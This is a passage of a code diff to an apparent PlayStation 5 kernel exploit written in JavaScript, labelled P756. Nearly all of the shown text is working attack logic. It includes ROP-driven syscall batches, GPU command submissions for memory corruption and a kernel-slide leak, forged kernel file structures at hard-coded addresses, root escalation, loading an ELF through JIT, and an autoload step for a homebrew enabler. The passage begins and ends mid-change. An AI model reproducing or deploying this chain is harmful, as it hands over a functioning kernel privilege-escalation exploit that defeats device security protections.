+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
+      calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
+      calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
+      if (!P756_EXP.splitFree) {
+        calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
+        calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
+        calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+      }
+    }
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, P756_R9_D9B), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -751,7 +900,7 @@ function poc_run() {
   if (R >= 10 && R <= 14) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd' + R });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, R === 10 ? P756_R10_DUP : 680), tag: 'd' + R });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -760,27 +909,60 @@ function poc_run() {
     if (q.stop) return [p756E()];
     const calls = [];
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
+    // True late split-free: prepare COW/GPUW for P2 only now and free it
+    // immediately before the cap8192->cap16384 growth so the active cap16k
+    // table is allocated from the second donor.
+    if (P756_EXP.splitFree) {
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2R15'));
+      calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2R15'));
+      calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2R15'));
+    }
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
-    calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR3'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3'));
+    p756PushPm4(q, calls, q.pm4, 'cmdR3');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3'));
-    calls.push(p756S(4, [q.sv0, q.pm4P2, P756_PAGES * 0x1c], 'writeCmdR3b'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3b'));
+    p756PushPm4(q, calls, q.pm4P2, 'cmdR3b');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3b'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3b'));
+    if (q.drainFd >= 0) { calls.push(p756S(6, [q.drainFd], 'closeDrain')); q.drainFd = -1; }
+    if (q.drain2Fd >= 0) { calls.push(p756S(6, [q.drain2Fd], 'closeDrain2')); q.drain2Fd = -1; }
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R >= 16 && R < 16 + q.injN) {
+  if (q.growStart > 0 && R >= q.growStart && R < q.growStart + P756_GROW_ROUNDS) {
+    if (q.stop) return [p756E()];
+    const idx = R - q.growStart;
+    const count = idx < 12 ? 680 : 30;
+    const calls = [];
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, count), tag: 'grow' + R });
+    calls.push(p756E());
+    q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return calls;
+  }
+  if (q.scan2R > 0 && R === q.scan2R) {
+    if (q.stop) return [p756E()];
+    const calls = [];
+    p756PushPm4(q, calls, q.pm4, 'cmdR3');
+    calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3'));
+    calls.push(p756S(240, [q.sleep50, 0], 'sleepR3'));
+    p756PushPm4(q, calls, q.pm4P2, 'cmdR3b');
+    calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3b'));
+    calls.push(p756S(240, [q.sleep50, 0], 'sleepR3b'));
+    if (q.drainFd >= 0) { calls.push(p756S(6, [q.drainFd], 'closeDrain')); q.drainFd = -1; }
+    if (q.drain2Fd >= 0) { calls.push(p756S(6, [q.drain2Fd], 'closeDrain2')); q.drain2Fd = -1; }
+    calls.push(p756E());
+    q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return calls;
+  }
+  if (R >= q.injStart && R < q.injStart + q.injN) {
     if (q.stop || !q.exploitReady) return [p756E()];
-    const tgt = q.targets[R - 16];
+    const tgt = q.targets[R - q.injStart];
     const calls = [];
     let orig;
     try {
-      orig = read_buffer(P756_DST + (tgt.region === 'c2' ? 2 * P756_VPLEN : P756_VPLEN) + tgt.pg * P756_SZ, P756_SZ);
+      orig = read_buffer(P756_DST + (tgt.region === 'c2' ? 0 : P756_VPLEN) + tgt.pg * P756_SZ, P756_SZ);
     } catch (e) { orig = new Uint8Array(P756_SZ); }
     const pb = new Uint8Array(P756_SZ); pb.set(orig, 0);
     const nfit = Math.min(q.kfakeVals.length, Math.max(0, Math.floor((P756_SZ - tgt.s) / 0x30)));
@@ -788,7 +970,7 @@ function poc_run() {
     write_buffer(q.pat, pb);
     const dstBase = (tgt.region === 'c2' ? P756_P2 : P756_P) + tgt.pg * P756_SZ;
     p756BuildWritePm4(q.pm4WB, P756_SRC, dstBase);
-    if (R === 16) {
+    if (R === q.injStart) {
       calls.push(p756S(478, [q.xferFd, 0, 0], 'seekA'));
       calls.push(p756S(4, [q.xferFd, q.srcBuf, P756_SZ], 'wA'));
       calls.push(p756S(478, [q.xferFd, 0, 0], 'seekA2'));
@@ -818,6 +1000,12 @@ function poc_run() {
     calls.push(p756S(3, [q.sv1, P756_CMD, 0x1c], 'readCmdWA'));
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBufW], 'submitWA'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepWA'));
+    if (P756_EXP.debugFakeReadback) {
+      calls.push(p756S(4, [q.sv0, q.pm4R, 0x1c], 'dbgCmdW'));
+      calls.push(p756S(3, [q.sv1, P756_CMD, 0x1c], 'dbgCmdR'));
+      calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBufW], 'dbgSubmit'));
+      calls.push(p756S(240, [q.sleep50, 0], 'dbgSleep'));
+    }
     for (let i = 0; i < q.candFds.length; i++) {
       calls.push(p756S(92, [q.candFds[i], 3, 0], 'gf' + i));
     }
@@ -1096,7 +1284,7 @@ function poc_run() {
       q.restoreBatchN = n;
       for (let k = 0; k < n; k++) {
         const tgt = tgts[q.restoreIdx + k];
-        const snapAddr = P756_DST + (tgt.region === 'c2' ? 2 * P756_VPLEN : P756_VPLEN) + tgt.pg * P756_SZ;
+        const snapAddr = P756_DST + (tgt.region === 'c2' ? 0 : P756_VPLEN) + tgt.pg * P756_SZ;
         const dstBase = (tgt.region === 'c2' ? P756_P2 : P756_P) + tgt.pg * P756_SZ;
         const desc = q.pm4Rst + k * 0x40;
         p756BuildWritePm4(desc, P756_SRC, dstBase);
@@ -1266,6 +1454,7 @@ function poc_run() {
       }
     } else if (q.phase === 'cleanup') {
       q.cleanupN = 0;
+      q.cleanupInitQueued = false;
       if (q.closeEnabled && q.cleanupCur <= q.cleanupEnd) {
         const n = Math.min(P756_CLOSE_PER_ROUND, q.cleanupEnd - q.cleanupCur + 1);
         q.cleanupStartUsed = q.cleanupCur;
@@ -1273,9 +1462,12 @@ function poc_run() {
         const raw = [];
         for (let i = 0; i < n; i++) raw.push(t.pop_rax, 6, t.pop_rdi, q.cleanupCur + i, t.syscall_wrapper);
         calls.push({ raw, tag: 'closeBatch' });
+        if (q.cleanupCur + n > q.cleanupEnd) q.cleanupInitQueued = true;
+      } else {
+        q.cleanupInitQueued = true;
       }
-      if (R === P756_ROUNDS - 1) {
-        const init = [q.gcFd, q.shmFd, q.shm2Fd, q.xferFd, q.sv0, q.sv1, q.zeroFd];
+      if ((q.cleanupInitQueued || R === P756_ROUNDS - 1) && !q.cleanupInitDone) {
+        const init = [q.gcFd, q.shmFd, q.shm2Fd, q.xferFd, q.drainFd, q.drain2Fd, q.sv0, q.sv1, q.zeroFd];
         const seen = {}; let ci = 0;
         for (const fd of init) {
           if (fd >= 0 && !seen[fd] && ci < 20) { calls.push(p756S(6, [fd], 'ci' + (ci++))); seen[fd] = 1; }
@@ -1289,21 +1481,274 @@ function poc_run() {
   return false;
 }
 
+function p756ApplyTail(q, idx, tailChunks) {
+  const tail = q.tails && q.tails[idx];
+  const tbBase = tail ? (q.targets || []).find(t => t.base) : null;
+  const tb = tbBase || ((q.targets || []).find(t => !t.base) || (q.targets && q.targets[0]) || null);
+  if (!tail || !tb || !tail.page) { q.exploitReady = false; return false; }
+  q.basePath = tbBase ? 1 : 0;
+  q.tailIdx = idx;
+  q.tailChunks = tailChunks;
+  q.p24FromC2 = tail.region === 'c2';
+  const p24pg = tail.pg;
+  q.p24pg = p24pg; q.tbBpg = tb.pg; q.tbOff = tb.s; q.tbFp = tb.fp; q.tbCount = tb.count;
+  q.tbFromC2 = tb.region === 'c2';
+  const kBase = tail.big;
+  const k24 = BigInt.asUintN(64, kBase + BigInt(tailChunks) * 0x4000n);
+  const realFp = BigInt(tb.fp);
+  const kfakeA = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF));
+  const kfakeB = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF2));
+  const kfakeC = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF3));
+  const kfakeD = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF4));
+  const kfakeE = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF5));
+  const kfakeF = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF6));
+  const kfakeG = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF7));
+  const kfakeH = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF8));
+  const kfakeI = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF9));
+  const kfakeJ = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF10));
+  const kfakeK = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF11));
+  const kfakeL = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF12));
+  const kfakeM = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF13));
+  const kfakeN = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF14));
+  const kfakeO = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF15));
+  const kfakeP = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF16));
+  const kfakeQ = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF17));
+  const kfakeR = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF18));
+  const kfakeS = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF19));
+  const kfakeT = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF20));
+  const kfakeU = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF21));
+  const kfakeV = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OFF22));
+  const fakeOpsKVA = BigInt.asUintN(64, k24 + BigInt(P756_FAKE_OPS));
+  q.fakeOps = fakeOpsKVA;
+  const wrTarget = BigInt.asUintN(64, k24 + BigInt(P756_WRITE_OFF));
+  const fdataA = BigInt.asUintN(64, wrTarget - 0x1cn);
+  const fdataB = BigInt.asUintN(64, (realFp + 0x10n) - 0xbcn);
+  const fdataC = BigInt.asUintN(64, (realFp + 0x14n) - 0xbcn);
+  const fdataD = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataE = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataF = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataG = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const wr32 = BigInt.asUintN(64, k24 + BigInt(P756_WRITE32_OFF));
+  const fdataH = BigInt.asUintN(64, realFp + 0x10n);
+  const fdataI = BigInt.asUintN(64, (realFp + 0x24n) - 0xbcn);
+  const fdataJ = BigInt.asUintN(64, (realFp + 0x28n) - 0xbcn);
+  const fdataK = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataL = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataM = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataN = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataO = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataP = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const fdataQ = BigInt.asUintN(64, wrTarget - 0xbcn);
+  const foChmodAddr = BigInt.asUintN(64, P756_SHMOPS + q.slide + 0x40n);
+  const scratchAddr = BigInt.asUintN(64, k24 + BigInt(P756_SCRATCH_OFF));
+  const fdataR = BigInt.asUintN(64, foChmodAddr - 0x14n);
+  const fdataS = BigInt.asUintN(64, foChmodAddr - 0xbcn);
+  const fdataT = BigInt.asUintN(64, (foChmodAddr + 4n) - 0xbcn);
+  const fdataU = BigInt.asUintN(64, scratchAddr - 4n);
+  const fdataV = BigInt.asUintN(64, scratchAddr - 0xbcn);
+  q.newFoLow = Number((0x804753e8n + q.slide) & 0xffffffffn);
+  q.wr32 = wr32;
+  const fops = BigInt.asUintN(64, P756_SHMOPS + q.slide);
+  q.fakeK = kfakeA; q.fakeK2 = kfakeB; q.wrTarget = wrTarget; q.origFp = realFp;
+  q.expWrite = P756_WRITE_MODE & 0x1ff;
+  q.kBase = kBase;
+  q.expRead = Number(kBase & 0xffffffffn);
+  q.readSafe = (q.slide > 0n && q.slideCount >= 2);
+  q.twentyTwo = ((tb.s + 43 * 0x30 + 8) <= P756_SZ);
+  const page24 = new Uint8Array(P756_SZ);
+  page24.set(tail.page, 0);
+  const DBG_S = BigInt.asUintN(64, 0xffffffff81c94064n + q.slide);
+  q.dbgS = DBG_S;
+  q.testVA = BigInt(P756_SRC + 0x3f00);
+  const MASK_ADDR = BigInt.asUintN(64, 0xffffffff837c9e30n + q.slide);
+  const HASH_ADDR = BigInt.asUintN(64, 0xffffffff837c9e38n + q.slide);
+  const DMAP1_ADDR = BigInt.asUintN(64, 0xffffffff83d89294n + q.slide);
+  const DMAP2_ADDR = BigInt.asUintN(64, 0xffffffff83d89298n + q.slide);
+  const STATIC_RDS = [MASK_ADDR, MASK_ADDR + 4n, HASH_ADDR, HASH_ADDR + 4n, DMAP1_ADDR, DMAP2_ADDR, DBG_S, DBG_S + 4n, DBG_S + 8n, DBG_S + 0xcn, DBG_S + 0x24n, DBG_S + 0x28n, DBG_S + 0x88n, DBG_S + 0x8cn];
+  const extOffs = [0x1900, 0x1a00, 0x1b00, 0x1c00, 0x1d00, 0x1e00, 0x2000, 0x2100, 0x2200, 0x2300, 0x2400, 0x2500, 0x2600, 0x2700, 0x2800, 0x2900, 0x2a00, 0x2b00, 0x2c00, 0x2d00, 0x2e00, 0x2f00];
+  const extFds = STATIC_RDS.map((a) => BigInt.asUintN(64, a - 0xbcn)).concat([0n, 0n, 0n, 0n, 0n, 0n, 0n, 0n]);
+  const offs = [P756_FAKE_OFF, P756_FAKE_OFF2, P756_FAKE_OFF3, P756_FAKE_OFF4, P756_FAKE_OFF5, P756_FAKE_OFF6, P756_FAKE_OFF7, P756_FAKE_OFF8, P756_FAKE_OFF9, P756_FAKE_OFF10, P756_FAKE_OFF11, P756_FAKE_OFF12, P756_FAKE_OFF13, P756_FAKE_OFF14, P756_FAKE_OFF15, P756_FAKE_OFF16, P756_FAKE_OFF17, P756_FAKE_OFF18, P756_FAKE_OFF19, P756_FAKE_OFF20, P756_FAKE_OFF21, P756_FAKE_OFF22].concat(extOffs);
+  const fdsA = [fdataA, fdataB, fdataC, fdataD, fdataE, fdataF, fdataG, fdataH, fdataI, fdataJ, fdataK, fdataL, fdataM, fdataN, fdataO, fdataP, fdataQ, fdataR, fdataS, fdataT, fdataU, fdataV].concat(extFds);
+  q.slotOffs = offs;
+  for (let i = 0; i < offs.length; i++) {
+    p756PutU64(page24, offs[i] + 0x00, fdsA[i]);
+    p756PutU64(page24, offs[i] + 0x08, fops);
+    p756PutU32(page24, offs[i] + 0x20, 0);
+    p756PutU32(page24, offs[i] + 0x24, (P756_FAKE_FLAGS & ~0xff00) | ((i & 0xff) << 8));
+    p756PutU32(page24, offs[i] + 0x28, P756_FAKE_REFCOUNT);
+  }
+  p756PutU64(page24, P756_FAKE_OFF16 + 0x08, fakeOpsKVA);
+  p756PutU64(page24, P756_FAKE_OPS + 0x40, BigInt.asUintN(64, 0xffffffff804753e8n + q.slide));
+  p756PutU32(page24, P756_WRITE_OFF - 8, 1);
+  p756PutU32(page24, P756_WRITE_OFF - 4, 1);
+  p756PutU32(page24, P756_WRITE_OFF, 0);
+  p756PutU32(page24, P756_SCRATCH_OFF, 0);
+  p756PutU32(page24, P756_SCRATCH_OFF + 4, 0);
+  p756PutU32(page24, P756_SCRATCH_OFF + 0x18, 0);
+  write_buffer(q.srcBuf, page24);
+  const kfakes = [kfakeA, kfakeB, kfakeC, kfakeD, kfakeE, kfakeF, kfakeG, kfakeH, kfakeI, kfakeJ, kfakeK, kfakeL, kfakeM, kfakeN, kfakeO, kfakeP, kfakeQ, kfakeR, kfakeS, kfakeT, kfakeU, kfakeV].concat(extOffs.map((o) => BigInt.asUintN(64, k24 + BigInt(o))));
+  q.kfakeVals = kfakes;
+  q.pageBOrig = null;
+  const p24Addr = (q.p24FromC2 ? P756_P2 : P756_P) + p24pg * P756_SZ;
+  p756BuildWritePm4(q.pm4W24, P756_SRC, p24Addr);
+  p756BuildWritePm4(q.pm4R, p24Addr, P756_DST + P756_VPLEN + p24pg * P756_SZ);
+  q.exploitReady = true;
+  q.leak = tail.desc;
+  q.note = `tailTry=${idx + 1}/${q.tails.length}|kBase=0x${kBase.toString(16)}|k24=0x${k24.toString(16)}|kfakeA=0x${kfakeA.toString(16)}|kfakeB=0x${kfakeB.toString(16)}|realFp=0x${realFp.toString(16)}|fops=0x${fops.toString(16)}|slide=0x${q.slide.toString(16)}|readSafe=${q.readSafe ? 1 : 0}|twentyTwo=${q.twentyTwo ? 1 : 0}|base=${q.basePath}|tb=${tb.region || '?'}:p${tb.pg}:0x${tb.s.toString(16)}|tbFp=${tb.fp}|tbCnt=${tb.count}/${tb.total}|cands=${tb.cands.join('+')}`;
+  return true;
+}
+
+function p756SetupExploit(q, c1, c2, tailChunks, expectedDups) {
+  const start = q.firstDup, end = q.lastDup, cnt = end - start + 1;
+  q.closeEnabled = (start > 0 && end >= start && cnt === expectedDups);
+  q.cleanupCur = start; q.cleanupEnd = end;
+  q.exploitReady = false;
+  q.tailChunks = tailChunks;
+  q.tailIdx = 0;
+  const cand = [];
+  for (const pair of [[c2, 'c2'], [c1, 'c1']]) {
+    const scan = pair[0], region = pair[1];
+    for (const t of scan.tails) {
+      const page = new Uint8Array(P756_SZ);
+      try { page.set(scan.b.subarray(t.pg * P756_SZ, (t.pg + 1) * P756_SZ), 0); } catch (e) {}
+      cand.push({ region, pg: t.pg, val: t.val, big: t.big, zero: t.zero, o0: t.o0 || '0', tail16: t.tail16 || '0', strong: !!t.strong, page, desc: `${region}:p${t.pg}:0x${t.val}:z${t.zero}:t16=0x${t.tail16 || '0'}${t.strong ? ':S' : ':w'}` });
+    }
+  }
+  cand.sort((a, b) => {
+    const as = a.strong ? 1 : 0, bs = b.strong ? 1 : 0;
+    if (as !== bs) return bs - as;
+    if (a.zero !== b.zero) return b.zero - a.zero;
+    const ar = a.region === 'c2' ? 0 : 1, br = b.region === 'c2' ? 0 : 1;
+    if (ar !== br) return ar - br;
+    return a.pg - b.pg;
+  });
+  const strictCand = cand.filter(c => c.strong);
+  q.tails = strictCand;
+  q.leakCand = cand.map(c => c.desc);
+  q.leak = strictCand.length > 0 ? strictCand[0].desc : 'none';
+  q.wantFake = p756FgetflExpected(P756_FAKE_FLAGS);
+  q.slotWant = [];
+  for (let i = 0; i < P756_RUNLEN; i++) q.slotWant.push(p756FgetflExpected((P756_FAKE_FLAGS & ~0xff00) | ((i & 0xff) << 8)) >>> 0);
+  let basePath = 0;
+  let targets = [];
+  // Only use a cap16k base page from a donor that has strict tail candidates;
+  // a mismatched donor base path can hang when tail comes from the other side.
+  const PAY0 = 0x20007ffffffffffn, PAY1 = 0x4000000001fffffn;
+  for (const pair of [[c2, 'c2'], [c1, 'c1']]) {
+    const scan = pair[0], region = pair[1];
+    // The active cap16k table can live on either donor, independent of which
+    // donor supplied the retired-tail KVA pointer.
+    for (const bp of scan.cap16k) {
+      const sb = 8 + 14 * 0x30;
+      const off = bp * P756_SZ + sb;
+      const fp0 = p756U64(scan.b, off);
+      if (fp0 > 0x1000n &&
+          p756U64(scan.b, off + 8) === PAY0 &&
+          p756U64(scan.b, off + 0x10) === PAY1) {
+        targets.push({ region, pg: bp, s: sb, fp: fp0.toString(), count: 341, total: 341, cands: [14], base: true });
+        basePath = 1;
+        break;
+      }
+    }
+  }
+  const scanned = p756ScanTargets(c2, 'c2', q).concat(p756ScanTargets(c1, 'c1', q));
+  for (const tc of scanned) {
+    let dupPg = false;
+    for (const have of targets) if (have.region === tc.region && have.pg === tc.pg) { dupPg = true; break; }
+    if (!dupPg) targets.push(tc);
+  }
+  targets.sort((a, b) => {
+    const ab = a.base ? 1 : 0, bb = b.base ? 1 : 0;
+    if (ab !== bb) return bb - ab;
+    return b.count - a.count;
+  });
+  q.targets = targets.slice(0, P756_MAX_TARGETS);
+  const candSet = new Set();
+  for (const tg of q.targets) for (const fd of tg.cands) candSet.add(fd);
+  const candSorted = Array.from(candSet).sort((a, b) => a - b);
+  q.candFds = candSorted.length > P756_MAX_CAND_FDS ? candSorted.slice(0, P756_MAX_CAND_FDS) : candSorted;
+  q.injOk = 0; q.injLastErr = 0;
+  q.basePath = basePath;
+  q.mntPath = p756Str(P756_MNT_PATH); q.fstypePath = p756Str('devfs');
+  q.fstypeKey = p756Str('fstype'); q.fspathKey = p756Str('fspath');
+  q.iov = p756M(0x40);
+  write64(q.iov + 0, BigInt(q.fstypeKey)); write64(q.iov + 8, 7n);
+  write64(q.iov + 16, BigInt(q.fstypePath)); write64(q.iov + 24, 6n);
+  write64(q.iov + 32, BigInt(q.fspathKey)); write64(q.iov + 40, 7n);
+  write64(q.iov + 48, BigInt(q.mntPath)); write64(q.iov + 56, BigInt(P756_MNT_PATH.length + 1));
+  q.mp4Path = p756Str(P756_MP4_PATH); q.devstatPath = p756Str(P756_DEVSTAT_PATH); q.dmemcntPath = p756Str(P756_DMEMCNT_PATH); q.decidPath = p756Str(P756_DECID_PATH); q.mp4decidPath = p756Str(P756_MP4DECID_PATH);
+  const tb = q.targets.length > 0 ? q.targets[0] : null;
+  if (strictCand.length > 0 && tb) {
+    p756ApplyTail(q, 0, tailChunks);
+    q.note = `${q.note}|strict=${strictCand.length}/${cand.length}`;
+  } else {
+    q.note = `no-tail-or-tb strict=${strictCand.length}/${cand.length} tails=${c1.tails.length}|c2=${c2.tails.length} tb=${tb ? 1 : 0} base=${basePath}`;
+    q.exploitReady = false;
+  }
+  return q.note;
+}
+
+function p756EmitFinal(q, err) {
+  p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
+  const okAll = !!(q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk);
+  globalThis.PS5_PROBE_SUCCESS = okAll;
+  globalThis.PS5_PROBE_KIND = 'P756';
+  if (okAll) globalThis.PS5_PROBE_MESSAGE = '';
+  else if (!q.exploitReady) globalThis.PS5_PROBE_MESSAGE = (q.stop && q.lastDup < 0) ? 'probe setup failed (early stage / GPU submit)' : ((q.tails && q.tails.length) ? 'tail candidate invalid' : 'tail page missed');
+  else if (q.hitFd < 0) globalThis.PS5_PROBE_MESSAGE = 'tail hit but fd-table target missed';
+  else if (!q.verifyOk) globalThis.PS5_PROBE_MESSAGE = 'verified fd but write check failed';
+  else if (!q.dbgRootFinal) globalThis.PS5_PROBE_MESSAGE = 'root escalation did not finish';
+  else if (!q.jxOk) globalThis.PS5_PROBE_MESSAGE = 'JIT/ELF stage failed';
+  else globalThis.PS5_PROBE_MESSAGE = 'probe incomplete';
+  if (okAll && globalThis.INKJET_UI !== true && globalThis.HEN_AUTO_LOAD !== false) {
+    try { p756HenAutoload(); } catch (e) {}
+  }
+  return okAll;
+}
+
 function poc_done() {
-  const v = globalThis.POC_PREV, R = globalThis.POC_ROUND;
+  const v = globalThis.POC_PREV;
   const q = p756;
   const num = (x) => (x === null || x === undefined ? -2 : Number(BigInt.asIntN(64, x)));
   const rv = (tag) => num(v[q.ridx[tag]]);
+  const SC = (globalThis.CLOSE_APPCACHE !== false);
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Detection pre-round: classify the fstat sweep, confirm the SQLite WAL appcache
+    // (a 32768B -shm among >=2 regular files) and pick the exact close set.
+    const T = { 0x8000: 'r', 0xc000: 's', 0x2000: 'c', 0x1000: 'p', 0x4000: 'd', 0x6000: 'b', 0xa000: 'l' };
+    let prof = '', reg = [], appFds = [], haveShm = false;
+    try {
+      const all = read_buffer(q.statBuf, 0x800);
+      for (let fd = 0; fd <= 15; fd++) {
+        const o = fd * 0x80, mode = all[o + 8] | (all[o + 9] << 8);
+        if (mode === 0) { prof += '.'; continue; }
+        const ifmt = mode & 0xf000; prof += (T[ifmt] || '?');
+        if (ifmt === 0x8000 && fd >= 4) {
+          let sz = 0; for (let i = 0; i < 6; i++) sz += all[o + 0x48 + i] * Math.pow(256, i);
+          reg.push(fd + ':' + sz); appFds.push(fd); if (sz === 32768) haveShm = true;
+        }
+      }
+    } catch (e) { prof = 'err'; }
+    q.doClose = (haveShm && appFds.length >= 2);
+    q.appcacheFds = q.doClose ? appFds : [];
+    p756Sync('CONSOLE_PRE', `smartClose=${q.doClose ? 1 : 0}|close=${q.appcacheFds.join(',')}|reg=${reg.join(',')}|prof=${prof}`);
+    return false;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
-    q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2'); q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
+    const drainActive = Object.values(P756_EXP.drainWrites || {}).reduce((a, b) => a + b, 0) > 0;
+    q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2');
+    q.drainFd = drainActive ? rv('drain_shm') : -1; q.drain2Fd = drainActive ? rv('drain_shm2') : -1;
+    q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
     try {
       const b = read_memory(q.sv, 8, 'P756SV');
